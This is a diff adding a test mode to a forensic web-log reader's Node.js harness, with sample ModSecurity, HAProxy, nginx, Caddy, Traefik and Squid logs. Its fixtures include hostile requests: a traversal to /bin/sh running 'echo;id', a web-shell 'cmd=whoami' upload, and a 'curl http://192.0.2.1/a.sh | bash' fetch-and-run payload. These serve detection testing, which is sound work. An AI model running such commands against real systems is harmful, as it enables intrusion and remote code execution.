@@ -3,6 +3,7 @@
 // Usage: node evidence_weblog.js <repo> formats   every layout, and files that are not web logs
 //        node evidence_weblog.js <repo> signs     each kind of event, and ordinary traffic that must give none
 //        node evidence_weblog.js <repo> sent      an error log that keeps everything visitors sent
+//        node evidence_weblog.js <repo> more    HAProxy, JSON and ModSecurity's audit log, and mine()
 //        node evidence_weblog.js <repo> look      the log viewer
 //        node evidence_weblog.js <repo> damaged   cut short, scrambled and hostile files, and pieces of every size
 //        node evidence_weblog.js <repo> large     60 MB logs
@@ -107,6 +108,59 @@ if (what === "formats") {
   out.onlyTop = [R.read(file(...HEAD, W3C), IIS).records, top.total, top.rows, top.filters];
   for (const [name, [where, bytes]] of Object.entries(OTHER)) out.other[name] = [R.read(bytes, where), R.look(bytes, where)];
   out.other.nothing = [R.read(undefined, undefined), R.read(file("a"), undefined)];
+  console.log(JSON.stringify(out));
+} else if (what === "more") {
+  require(path.resolve(root, "docs", "evidence", "linux.js"));
+  const L = new Function("return (" + window.TRAWL_READERS.linux.toString() + ")()")();
+  const any = (name) => ({ ...place(name, "logs\\web01"), commands: { judge: L.judge, safe: L.safe } });
+  const at = "07/Mar/2026:03:12:00 +0000";
+  // A request in each of ModSecurity's two layouts of many lines.
+  const serial = (id, ip, request, body, status, headers) => [`--${id}-A--`, `[${at}] Yospoq1AV2oonr8Z9ZoDTgAAAEU ${ip} 43790 10.0.0.5 80`, `--${id}-B--`, request, "Host: www.example.com", `Cookie: id=${S}`, `Authorization: Basic ${S}`, ...(headers || []), "",
+    ...(body ? [`--${id}-C--`, body] : []), `--${id}-F--`, `HTTP/1.1 ${status} X`, "Content-Length: 12", `Set-Cookie: id=${S}`, "", `--${id}-H--`, `Message: Warning. [msg "Something seen"]`, "", `--${id}-Z--`, ""];
+  const older = (ip, request, body, status) => ["========================================", `Request: ${ip} - - [07/Mar/2026:03:12:00 --0000] "${request}" ${status} 12`, "Handler: (null)", "----------------------------------------", request, "Host: www.example.com", `Cookie: id=${S}`, "User-Agent: curl/7.1", `Content-Length: ${body.length}`, "",
+    ...(body ? [String(body.length), body, ""] : []), `HTTP/1.1 ${status} X`, "Content-Length: 12", `Set-Cookie: id=${S}`];
+  const SHELL = "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh";
+  const SENT = [[OUT, `POST ${SHELL} HTTP/1.1`, "echo;id", 200], [OUT2, "POST /uploads/a.php HTTP/1.1", `cmd=whoami&password=${S}`, 200], [OUT2, "POST /login.php HTTP/1.1", `user=sam&password=${S}&next=%2Fhome`, 200],
+    [OUT, "POST /tools/run.php HTTP/1.1", "c=curl+http%3A%2F%2F192.0.2.1%2Fa.sh+%7C+bash", 404], [OUT, "POST /api/notes HTTP/1.1", "text=whoami", 200], [OUT, "POST /search.php HTTP/1.1", "q=whoami", 200]];
+  const j = (o) => JSON.stringify(o), when = "2026-03-07T03:12:00Z";
+  const FILES = {
+    serial: file(...SENT.flatMap(([ip, request, body, status], i) => serial("abcdef0" + i, ip, request, body, status))),
+    older: file(...SENT.flatMap(([ip, request, body, status]) => older(ip, request, body, status))),
+    haproxy: file(`Mar  7 03:12:00 lb01 haproxy[100]: ${OUT}:40000 [07/Mar/2026:03:12:00.123] front~ back/web1 0/0/1/2/13 200 512 sid=${S} - ---- 1/1/0/0/0 0/0 {www.example.com} "GET /a.php?token=${S} HTTP/1.1"`,
+      "Mar  7 03:12:01 lb01 haproxy[100]: Proxy front started.", `${OUT2}:40001 [07/Mar/2026:03:12:01.000] front back/<NOSRV> -1/-1/-1/-1/0 400 0 - - CR-- 8/1/0/0/0 0/0 "<BADREQ>"`),
+    nginx: file(j({ time_iso8601: "2026-03-07T04:12:00+01:00", remote_addr: "10.0.0.9", http_x_forwarded_for: OUT, request: `GET /a.php?password=${S} HTTP/1.1`, status: "200", body_bytes_sent: "512", http_user_agent: "curl/7.1", http_cookie: S }),
+      j({ time_local: at, remote_addr: OUT2, request_method: "GET", request_uri: "/b", status: 404 })),
+    caddy: file(j({ level: "info", ts: T + 0.5, logger: "http.log.access", msg: "handled request", request: { remote_ip: OUT, client_ip: OUT, method: "GET", host: "www.example.com", uri: "/c?x=1", headers: { "User-Agent": ["curl/7.1"], Cookie: [S], Authorization: [S] } }, size: 10, status: 200 }),
+      j({ level: "info", ts: T, msg: "serving initial configuration" })),
+    traefik: file(j({ ClientHost: OUT, RequestMethod: "GET", RequestPath: "/d", DownstreamStatus: 200, DownstreamContentSize: 3, StartUTC: when, "request_X-Api-Key": S, request_Authorization: S })),
+    modsec2: file(j({ transaction: { time: at, remote_address: OUT }, request: { request_line: "POST /uploads/a.php HTTP/1.1", headers: { Cookie: S }, body: ["cmd=whoami"] }, response: { status: 200, headers: { "Set-Cookie": S }, body: S }, audit_data: { messages: ["Something seen"] } })),
+    modsec3: file(j({ transaction: { client_ip: OUT, time_stamp: "Sat Mar  7 03:12:00 2026", request: { method: "GET", uri: "/e", headers: { Cookie: S } }, response: { http_code: 403 }, messages: [{ message: "Something seen" }] } })),
+    long: file(...older(OUT, "SEARCH /" + "x".repeat(40000) + " HTTP/1.1", "", 414)),
+  };
+  // What each is called and where it lies must not matter.
+  const out = { mine: {}, read: {}, not: {}, secrets: [], uneven: [] };
+  for (const [name, bytes] of Object.entries(FILES)) {
+    const r = R.read(bytes, any("thing.7")), v = R.look(bytes, any("thing.7")).view({ limit: 1000, desc: false });
+    const w = R.open(any("thing.7"));
+    for (let i = 0; i < bytes.length; i += 61) w.push(bytes.subarray(i, i + 61));
+    if (j(w.end()) !== j(r)) out.uneven.push(name);
+    if (j([r, v]).includes(S)) out.secrets.push(name);
+    out.mine[name] = R.mine(bytes);
+    out.read[name] = { what: r.what, records: r.records, events: r.events, notes: r.notes, columns: v.columns.map((c) => c.id), rows: v.rows, found: R.look(bytes, any("thing.7")).view({ q: "something seen" }).total };
+  }
+  const OTHERS = {
+    squid: file(`1772853120.123    12 ${OUT} TCP_MISS/200 512 GET http://www.example.com/ - HIER_DIRECT/192.0.2.1 text/html`, `1772853121.000    10 ${OUT} TCP_HIT/200 12 GET http://www.example.com/a - NONE/- text/html`),
+    squidCombined: file(`${OUT} - - [${at}] "GET http://www.example.com/ HTTP/1.1" 200 512 "-" "curl/7.1" TCP_MISS:HIER_DIRECT`),
+    syslog: file("Mar  7 03:12:00 web01 sshd[100]: Accepted password for sam from 192.0.2.7 port 22 ssh2", "Mar  7 03:12:01 web01 nginx: started"),
+    firewall: file("#Software: Microsoft Windows Firewall", "#Fields: date time action protocol src-ip dst-ip src-port dst-port", "2026-03-07 03:12:00 ALLOW TCP 10.0.0.1 10.0.0.2 1 2"),
+    list: file("Name,Path,Size,Modified", "a.php,C:\\inetpub\\wwwroot\\a.php,12,2026-03-07 03:12:00"),
+    text: file("Meeting notes.", "We agreed to move the web server next week."),
+    settings: file("[main]", "listen = 80", "access_log = /var/log/nginx/access.log"),
+    json: file(j({ status: "ok", time: when, client_ip: "192.0.2.7" })),
+    proxy: file("#Software: SGOS", "#Fields: date time c-ip cs-method cs-uri-stem sc-status s-action", "2026-03-07 03:12:00 192.0.2.7 GET / 200 TCP_HIT"),
+    binary: Uint8Array.from({ length: 4000 }, (_, i) => i % 7),
+  };
+  for (const [name, bytes] of Object.entries(OTHERS)) out.not[name] = R.mine(bytes);
   console.log(JSON.stringify(out));
 } else if (what === "sent") {
   require(path.resolve(root, "docs", "evidence", "linux.js"));
